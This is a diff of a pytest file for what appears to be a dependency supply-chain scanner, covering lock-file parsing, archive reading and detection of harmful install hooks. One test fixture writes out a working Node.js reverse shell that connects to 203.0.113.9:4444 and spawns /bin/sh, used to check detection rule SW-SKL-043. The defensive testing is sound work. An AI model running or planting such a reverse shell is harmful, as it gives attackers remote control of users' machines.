@@ -81,21 +81,29 @@ def test_the_hashes_and_registries_of_lock_files():
     assert archives("package-lock.json", json.dumps(lock)) == (
         PinnedArchive("a", "1.0.0", (held,), True, True), PinnedArchive("b", "2.0.0", (held,), False), PinnedArchive("c", "3.0.0", ()))
     yarn = f'a@^1.0.0:\n  version "1.0.0"\n  resolved "https://registry.yarnpkg.com/a/-/a-1.0.0.tgz#x"\n  integrity sha512-{sha512}\n'
-    assert archives("yarn.lock", yarn) == (PinnedArchive("a", "1.0.0", (held,)),)
+    assert archives("yarn.lock", yarn) == (PinnedArchive("a", "1.0.0", (held,), True),)
     pnpm = f"lockfileVersion: '9.0'\npackages:\n  a@1.0.0:\n    resolution: {{integrity: sha512-{sha512}}}\n"
     assert archives("pnpm-lock.yaml", pnpm) == (PinnedArchive("a", "1.0.0", (held,)),)
     uv = ('version = 1\n[[package]]\nname = "a"\nversion = "1.0"\nsource = { registry = "https://pypi.org/simple" }\n'
           f'sdist = {{ url = "x", hash = "sha256:{HEX}" }}\nwheels = [{{ url = "y", hash = "sha256:{"cd" * 32}" }}]\n'
           '[[package]]\nname = "b"\nversion = "2.0"\nsource = { registry = "https://pypi.corp.example/simple" }\n')
-    assert archives("uv.lock", uv) == (PinnedArchive("a", "1.0", (f"sha256-{HEX}", "sha256-" + "cd" * 32)), PinnedArchive("b", "2.0", (), False))
+    assert archives("uv.lock", uv) == (PinnedArchive("a", "1.0", (f"sha256-{HEX}", "sha256-" + "cd" * 32), True), PinnedArchive("b", "2.0", (), False))
     poetry = (f'[[package]]\nname = "a"\nversion = "1.0"\nfiles = [{{ file = "a", hash = "sha256:{HEX}" }}]\n'
               '[[package]]\nname = "b"\nversion = "1.0"\n[package.source]\ntype = "legacy"\nurl = "https://pypi.corp.example/simple"\n')
-    assert archives("poetry.lock", poetry) == (PinnedArchive("a", "1.0", (f"sha256-{HEX}",)), PinnedArchive("b", "1.0", (), False))
-    pipfile = {"default": {"a": {"version": "==1.0", "hashes": [f"sha256:{HEX}"], "index": "pypi"}, "b": {"version": "==1.0", "index": "corp"}}}
-    assert archives("Pipfile.lock", json.dumps(pipfile)) == (PinnedArchive("a", "1.0", (f"sha256-{HEX}",)), PinnedArchive("b", "1.0", (), False))
+    assert archives("poetry.lock", poetry) == (PinnedArchive("a", "1.0", (f"sha256-{HEX}",), True), PinnedArchive("b", "1.0", (), False))
+    default = {"a": {"version": "==1.0", "hashes": [f"sha256:{HEX}"], "index": "pypi"}, "b": {"version": "==1.0", "index": "corp"},
+               "c": {"version": "==1.0"}}
+
+    def pipfile(*sources):
+        meta = {"sources": [{"name": name, "url": url} for name, url in sources]}
+        return [one.public for one in archives("Pipfile.lock", json.dumps({"_meta": meta, "default": default}))]
+
+    own, corp = ("pypi", "https://pypi.org/simple"), ("corp", "https://pypi.corp.example/simple")
+    assert pipfile(own, corp) == [True, False, False] and pipfile(own) == [True, False, True]
+    assert pipfile(("pypi", "https://pypi.corp.example/simple")) == [False, False, False]  # the name of a source says nothing
 
 
-@pytest.mark.parametrize("options, public", [("", True), ("--index-url https://pypi.org/simple\n", True),
+@pytest.mark.parametrize("options, public", [("", None), ("--index-url https://pypi.org/simple\n", None),
                                              ("--extra-index-url https://pypi.corp.example/simple\n", False)])
 def test_the_hashes_of_a_requirements_file(options, public):
     text = f"{options}a==1.0 \\\n  --hash=sha256:{HEX} \\\n  --hash sha256:{'cd' * 32}\nb==2.0\nc>=1 --hash=sha256:{HEX}\n"
@@ -111,13 +119,13 @@ def every(names):
 
 def test_an_archive_is_read_in_memory_with_both_files_of_one_name():
     data = tgz([("package/a.js", b"1"), ("./package/b.js", b"2"), ("package/a.js", b"3")])
-    assert read_package(data, every) == {"package/a.js": b"1", "package/b.js": b"2", "package/a.js#2": b"3"}
+    assert read_package(data, every) == (("package/a.js", b"1"), ("./package/b.js", b"2"), ("package/a.js", b"3"))
     first, second = tgz({"package/a.js": b"1"}), gzip.compress(b"")
-    assert read_package(first + second, every) == {"package/a.js": b"1"}
+    assert read_package(first + second, every) == (("package/a.js", b"1"),)
     out = io.BytesIO()
     with zipfile.ZipFile(out, "w") as archive:
         archive.writestr("p/__init__.py", "x = 1")
-    assert read_package(out.getvalue(), every) == {"p/__init__.py": b"x = 1"}
+    assert read_package(out.getvalue(), every) == (("p/__init__.py", b"x = 1"),)
 
 
 @pytest.mark.parametrize("data, limits", [
@@ -173,17 +181,46 @@ def test_what_a_python_installation_runs():
     assert says({"p-1.0/pyproject.toml": backend, "p-1.0/_own/b.py": main.encode()}, "PyPI") != []
 
 
-def test_a_name_that_stands_twice_is_judged_both_ways():
+def test_a_name_that_stands_more_than_once_is_judged_each_way():
     ordinary, harmful = npm("echo hi"), npm("node x.js", **{"x.js": SENDS})
-    assert says({**ordinary, "package/x.js": harmful["package/x.js"], "package/package.json#2": harmful["package/package.json"]}) != []
-    assert says({**harmful, "package/package.json#2": ordinary["package/package.json"]}) != []
+    for order in ([ordinary, harmful], [harmful, ordinary], [ordinary, harmful, ordinary]):
+        assert says([pair for files in order for pair in files.items()]) != []
+    many = [("package/package.json", b"{}" + b" " * n) for n in range(inside.COPIES_MAX + 1)]
+    assert inside.judge("npm", many, RULES).not_read == ("more than 8 files in it have one name",)
+    assert says({**ordinary, "package/x.js#2": SENDS.encode()}) == []  # a name of its own
+
+
+def test_the_files_are_taken_as_the_installer_takes_them():
+    files = npm("node x.js", **{"x.js": SENDS})
+    moved = {name.replace("package/", f"{n}/", 1): body for n, (name, body) in enumerate(files.items())}
+    assert says(moved) != []  # npm drops the first folder of each name, whatever it is
+    assert says({f"./{name}": body for name, body in files.items()}) != []
+    assert inside.judge("npm", {"package/lib/package.json": b"{}"}, RULES).not_read == ("it has no package.json where npm looks for one",)
+    assert inside.judge("PyPI", {"p/x.py": b""}, RULES).not_read == ("it has no setup.py or pyproject.toml where an installer looks for one",)
+
+
+@pytest.mark.parametrize("command", ["npm run setup", "yarn setup", "node --run setup", "run-s set*", "npm run first"])
+def test_a_script_that_a_hook_starts_by_name_is_an_installation_script(command):
+    package = {"scripts": {"install": command, "setup": "node x.js", "first": "npm run setup", "test": "node y.js"}}
+    assert says({"package/package.json": json.dumps(package).encode(), "package/x.js": SENDS.encode()}) != []
+    assert says({"package/package.json": json.dumps(package).encode(), "package/y.js": SENDS.encode()}) == []
 
 
 def test_what_is_not_read_is_said():
     big = inside.judge("npm", npm(**{"install.js": "//" + "x" * inside.FILE_MAX}), RULES)
-    assert big.not_read == ("package/install.js is larger than 2 MiB",)
+    assert big.not_read == ("a file that it runs is larger than 2 MiB",)
     late = inside.judge("npm", npm(**{"install.js": SENDS}), RULES, deadline=Deadline.after(0))
     assert late.not_read == ("the time for its code was used up",) and late.seen  # what the texts showed stays
+    chain = npm("node f0.js", **{f"f{n}.js": f"require('./f{n + 1}')" for n in range(8)})
+    assert "more files than are followed" in inside.judge("npm", chain, RULES).not_read[0]
+    wide = npm("node a.js", **{"a.js": "".join(f"require('./m{n}');" for n in range(90))}, **{f"m{n}.js": "1" for n in range(90)})
+    assert "more files than are followed" in inside.judge("npm", wide, RULES).not_read[0]
+
+
+def test_a_zero_byte_hides_nothing():
+    shell = "const s=require('net').connect(4444,'203.0.113.9');const c=require('child_process').spawn('/bin/sh');s.pipe(c.stdin);c.stdout.pipe(s)"
+    assert "SW-SKL-043" in [what for _severity, _path, what in says(npm(**{"install.js": shell}))]
+    assert "SW-SKL-043" in [what for _severity, _path, what in says(npm(**{"install.js": shell + "\0"}))]
 
 
 @pytest.mark.parametrize("package", [b"", b"[]", b'{"scripts": 3}', b'{"scripts": {"install": 3}, "bin": 3, "main": []}', b"[" * 100_000])
@@ -209,7 +246,7 @@ def test_the_findings():
     again = Dependency("PyPI", "reqeusts", "2", "requirements.txt", 9, "manifest")
     found = evaluate_packages([slip, again], [(lock, judged), (lock, judged)], RULES).findings
     assert [(one.rule_id, one.severity, one.location.path, one.location.line, one.location.member, one.location.member_line) for one in found] == [
-        ("SW-DEP-004", "high", "package-lock.json", 7, "npm:evil@1.0.0/package/install.js", 1),
+        ("SW-DEP-004", "high", "package-lock.json", 7, "npm:evil@1.0.0/install.js", 1),
         ("SW-DEP-003", "low", "requirements.txt", 3, None, None)]
     assert found[1].evidence == "reqeusts (PyPI) is one slip from requests, a widely used package"
 
